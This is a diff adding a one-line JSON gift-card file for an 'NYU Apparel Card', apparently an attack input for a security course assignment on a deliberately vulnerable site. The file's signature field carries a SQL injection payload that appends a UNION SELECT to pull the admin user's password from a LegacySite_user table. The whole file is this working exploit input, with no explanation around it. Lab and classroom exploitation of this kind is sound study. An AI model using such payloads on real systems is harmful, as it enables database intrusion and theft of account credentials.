@@ -1,0 +1,1 @@
+{"merchant_id": "NYU Apparel Card", "customer_id": "test123@test.com" , "total_value": "1", "records": [{"record_type": "amount_change", "amount_added": 2000, "signature": "1a28b290f826ac3545e82d4a9dcef352 'union SELECT password from LegacySite_user where username = 'admin'--" }]}
